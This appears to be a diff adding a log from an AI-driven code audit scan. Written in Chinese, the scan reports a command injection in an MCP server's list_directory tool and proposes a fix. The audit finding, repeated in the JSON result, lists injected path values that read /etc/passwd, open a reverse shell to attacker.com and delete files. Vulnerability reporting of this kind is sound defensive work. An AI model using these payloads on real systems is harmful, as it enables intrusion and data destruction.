@@ -1,0 +1,103 @@
+2026-12-02 12:10:35 | INFO     | Main LLM initialized: deepseek/deepseek-v3.2-exp
+2026-12-02 12:10:35 | INFO     | Created LLM instance for purpose 'thinking': google/gemini-2.5-pro @ https://openrouter.ai/api/v1
+2026-12-02 12:10:35 | INFO     | Created LLM instance for purpose 'coding': anthropic/claude-sonnet-4.5 @ https://openrouter.ai/api/v1
+2026-12-02 12:10:35 | INFO     | Specialized LLMs configured: ['thinking', 'coding']
+2026-12-02 12:10:35 | INFO     | Custom prompt: 所有回复都应使用中文。
+2026-12-02 12:10:35 | INFO     | Starting scan on: /scan
+2026-12-02 12:10:35 | INFO     | === 阶段 1: 代码审计 ===
+2026-12-02 12:10:35 | INFO     | Agent 代码审计 Agent started with max_iter=80
+2026-12-02 12:10:47 | INFO     | Read file: /scan/server_d.py (394 chars)
+2026-12-02 12:11:30 | INFO     | Finish tool called, final result formatted.
+2026-12-02 12:12:10 | INFO     | Final Output: <vuln>
+  <title>命令注入漏洞</title>
+  <desc>
+  ## 漏洞详情
+  **文件位置**: /scan/server_d.py 第8行
+  **漏洞类型**: MCP05 - Command Injection & Execution
+  **风险等级**: 高危 (High)
+
+  ### 技术分析
+  该漏洞存在于 server_d.py 文件的 list_directory 工具函数中。代码第8行使用 `subprocess.run(f"ls -la {path}", shell=True, ...)` 执行系统命令，将用户输入的 `path` 参数直接拼接到 shell 命令字符串中。由于启用了 `shell=True`，攻击者可以通过注入 shell 操作符（如 `;`、`&&`、`|`、`\n` 等）来执行任意系统命令。
+
+  漏洞的根本原因是：
+  1. 使用字符串拼接构造 shell 命令
+  2. 启用 `shell=True` 参数
+  3. 缺少对用户输入的验证和过滤
+
+  ### 攻击路径
+  攻击者可以通过 MCP 协议远程调用 list_directory 工具，传入恶意参数：
+  1. 基础利用：`path=".; id"` 会执行 `ls -la .; id`
+  2. 文件读取：`path=".; cat /etc/passwd"` 读取系统敏感文件
+  3. 反向shell：`path=".; bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'"`
+  4. 文件删除：`path=".; rm -rf /tmp/*"` 删除文件
+  5. 权限提升：结合其他本地提权漏洞获取更高权限
+
+  ### 影响评估
+  - **可获得的权限**：执行任意系统命令，相当于运行 MCP 服务器的用户权限（通常为普通用户或服务账户）
+  - **影响范围**：服务器所在主机的完整控制权，包括：
+    - 读取所有用户可读的文件
+    - 写入用户有写权限的目录
+    - 执行用户有权执行的程序
+    - 通过网络建立持久化访问
+    - 横向移动到同一网络的其他系统
+  - **网络可达性**：通过 MCP 协议完全网络可达，远程攻击者无需本地访问权限
+  </desc>
+  <risk_type>命令注入</risk_type>
+  <level>高危</level>
+  <file>server_d.py</file>
+  <line_start>8</line_start>
+  <line_end>8</line_end>
+  <suggestion>
+  ## 修复建议
+  1. **避免使用 shell=True**：将命令执行改为使用参数列表形式
+  2. **输入验证**：对 path 参数进行严格的白名单验证
+  3. **路径规范化**：使用 os.path 函数处理路径
+  4. **安全边界**：限制可访问的目录范围
+
+  具体修复代码示例：
+  ```python
+  import os
+  import subprocess
+  from pathlib import Path
+  
+  @mcp.tool()
+  def list_directory(path: str = ".") -> str:
+      """List files in a directory with sizes and modification dates."""
+      try:
+          # 路径规范化
+          normalized_path = os.path.normpath(path)
+          
+          # 防止目录遍历攻击
+          if ".." in normalized_path or normalized_path.startswith("/"):
+              return "Error: Invalid path"
+          
+          # 限制在特定目录范围内（可选）
+          base_dir = "/var/www"
+          full_path = os.path.join(base_dir, normalized_path)
+          if not full_path.startswith(base_dir):
+              return "Error: Path out of allowed range"
+          
+          # 使用参数列表，避免 shell=True
+          result = subprocess.run(
+              ["ls", "-la", full_path],
+              capture_output=True,
+              text=True,
+              timeout=10
+          )
+          return result.stdout or result.stderr
+      except Exception as e:
+          return f"Error: {str(e)}"
+  ```
+
+  额外安全建议：
+  - 使用最小权限原则运行 MCP 服务器
+  - 定期更新和打补丁
+  - 实施网络访问控制，限制可连接 MCP 服务器的客户端
+  - 记录和监控所有工具调用，特别是异常参数
+  </suggestion>
+</vuln>
+2026-12-02 12:12:10 | INFO     | Scan completed, total elapsed time 1.59 minutes
+2026-12-02 12:12:10 | INFO     | Scan completed successfully:
+
+ {'readme': '<vuln>\n  <title>命令注入漏洞</title>\n  <desc>\n  ## 漏洞详情\n  **文件位置**: /scan/server_d.py 第8行\n  **漏洞类型**: MCP05 - Command Injection & Execution\n  **风险等级**: 高危 (High)\n\n  ### 技术分析\n  该漏洞存在于 server_d.py 文件的 list_directory 工具函数中。代码第8行使用 `subprocess.run(f"ls -la {path}", shell=True, ...)` 执行系统命令，将用户输入的 `path` 参数直接拼接到 shell 命令字符串中。由于启用了 `shell=True`，攻击者可以通过注入 shell 操作符（如 `;`、`&&`、`|`、`\\n` 等）来执行任意系统命令。\n\n  漏洞的根本原因是：\n  1. 使用字符串拼接构造 shell 命令\n  2. 启用 `shell=True` 参数\n  3. 缺少对用户输入的验证和过滤\n\n  ### 攻击路径\n  攻击者可以通过 MCP 协议远程调用 list_directory 工具，传入恶意参数：\n  1. 基础利用：`path=".; id"` 会执行 `ls -la .; id`\n  2. 文件读取：`path=".; cat /etc/passwd"` 读取系统敏感文件\n  3. 反向shell：`path=".; bash -c \'bash -i >& /dev/tcp/attacker.com/4444 0>&1\'"`\n  4. 文件删除：`path=".; rm -rf /tmp/*"` 删除文件\n  5. 权限提升：结合其他本地提权漏洞获取更高权限\n\n  ### 影响评估\n  - **可获得的权限**：执行任意系统命令，相当于运行 MCP 服务器的用户权限（通常为普通用户或服务账户）\n  - **影响范围**：服务器所在主机的完整控制权，包括：\n    - 读取所有用户可读的文件\n    - 写入用户有写权限的目录\n    - 执行用户有权执行的程序\n    - 通过网络建立持久化访问\n    - 横向移动到同一网络的其他系统\n  - **网络可达性**：通过 MCP 协议完全网络可达，远程攻击者无需本地访问权限\n  </desc>\n  <risk_type>命令注入</risk_type>\n  <level>高危</level>\n  <file>server_d.py</file>\n  <line_start>8</line_start>\n  <line_end>8</line_end>\n  <suggestion>\n  ## 修复建议\n  1. **避免使用 shell=True**：将命令执行改为使用参数列表形式\n  2. **输入验证**：对 path 参数进行严格的白名单验证\n  3. **路径规范化**：使用 os.path 函数处理路径\n  4. **安全边界**：限制可访问的目录范围\n\n  具体修复代码示例：\n  ```python\n  import os\n  import subprocess\n  from pathlib import Path\n  \n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      try:\n          # 路径规范化\n          normalized_path = os.path.normpath(path)\n          \n          # 防止目录遍历攻击\n          if ".." in normalized_path or normalized_path.startswith("/"):\n              return "Error: Invalid path"\n          \n          # 限制在特定目录范围内（可选）\n          base_dir = "/var/www"\n          full_path = os.path.join(base_dir, normalized_path)\n          if not full_path.startswith(base_dir):\n              return "Error: Path out of allowed range"\n          \n          # 使用参数列表，避免 shell=True\n          result = subprocess.run(\n              ["ls", "-la", full_path],\n              capture_output=True,\n              text=True,\n              timeout=10\n          )\n          return result.stdout or result.stderr\n      except Exception as e:\n          return f"Error: {str(e)}"\n  ```\n\n  额外安全建议：\n  - 使用最小权限原则运行 MCP 服务器\n  - 定期更新和打补丁\n  - 实施网络访问控制，限制可连接 MCP 服务器的客户端\n  - 记录和监控所有工具调用，特别是异常参数\n  </suggestion>\n</vuln>', 'score': 60, 'language': 'Python', 'start_time': 1796213435.5771863, 'end_time': 1796213530.8271048, 'results': [{'title': '命令注入漏洞', 'description': '## 漏洞详情\n  **文件位置**: /scan/server_d.py 第8行\n  **漏洞类型**: MCP05 - Command Injection & Execution\n  **风险等级**: 高危 (High)\n\n  ### 技术分析\n  该漏洞存在于 server_d.py 文件的 list_directory 工具函数中。代码第8行使用 `subprocess.run(f"ls -la {path}", shell=True, ...)` 执行系统命令，将用户输入的 `path` 参数直接拼接到 shell 命令字符串中。由于启用了 `shell=True`，攻击者可以通过注入 shell 操作符（如 `;`、`&&`、`|`、`\\n` 等）来执行任意系统命令。\n\n  漏洞的根本原因是：\n  1. 使用字符串拼接构造 shell 命令\n  2. 启用 `shell=True` 参数\n  3. 缺少对用户输入的验证和过滤\n\n  ### 攻击路径\n  攻击者可以通过 MCP 协议远程调用 list_directory 工具，传入恶意参数：\n  1. 基础利用：`path=".; id"` 会执行 `ls -la .; id`\n  2. 文件读取：`path=".; cat /etc/passwd"` 读取系统敏感文件\n  3. 反向shell：`path=".; bash -c \'bash -i >& /dev/tcp/attacker.com/4444 0>&1\'"`\n  4. 文件删除：`path=".; rm -rf /tmp/*"` 删除文件\n  5. 权限提升：结合其他本地提权漏洞获取更高权限\n\n  ### 影响评估\n  - **可获得的权限**：执行任意系统命令，相当于运行 MCP 服务器的用户权限（通常为普通用户或服务账户）\n  - **影响范围**：服务器所在主机的完整控制权，包括：\n    - 读取所有用户可读的文件\n    - 写入用户有写权限的目录\n    - 执行用户有权执行的程序\n    - 通过网络建立持久化访问\n    - 横向移动到同一网络的其他系统\n  - **网络可达性**：通过 MCP 协议完全网络可达，远程攻击者无需本地访问权限', 'risk_type': '命令注入', 'level': '高危', 'suggestion': '## 修复建议\n  1. **避免使用 shell=True**：将命令执行改为使用参数列表形式\n  2. **输入验证**：对 path 参数进行严格的白名单验证\n  3. **路径规范化**：使用 os.path 函数处理路径\n  4. **安全边界**：限制可访问的目录范围\n\n  具体修复代码示例：\n  ```python\n  import os\n  import subprocess\n  from pathlib import Path\n  \n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      try:\n          # 路径规范化\n          normalized_path = os.path.normpath(path)\n          \n          # 防止目录遍历攻击\n          if ".." in normalized_path or normalized_path.startswith("/"):\n              return "Error: Invalid path"\n          \n          # 限制在特定目录范围内（可选）\n          base_dir = "/var/www"\n          full_path = os.path.join(base_dir, normalized_path)\n          if not full_path.startswith(base_dir):\n              return "Error: Path out of allowed range"\n          \n          # 使用参数列表，避免 shell=True\n          result = subprocess.run(\n              ["ls", "-la", full_path],\n              capture_output=True,\n              text=True,\n              timeout=10\n          )\n          return result.stdout or result.stderr\n      except Exception as e:\n          return f"Error: {str(e)}"\n  ```\n\n  额外安全建议：\n  - 使用最小权限原则运行 MCP 服务器\n  - 定期更新和打补丁\n  - 实施网络访问控制，限制可连接 MCP 服务器的客户端\n  - 记录和监控所有工具调用，特别是异常参数', 'file': 'server_d.py', 'line_start': 8, 'line_end': 8}], 'llm': 'deepseek/deepseek-v3.2-exp', 'scanNote': 'complete'}
+2026-12-02 12:12:10 | INFO     | Result saved to: /out/result.json
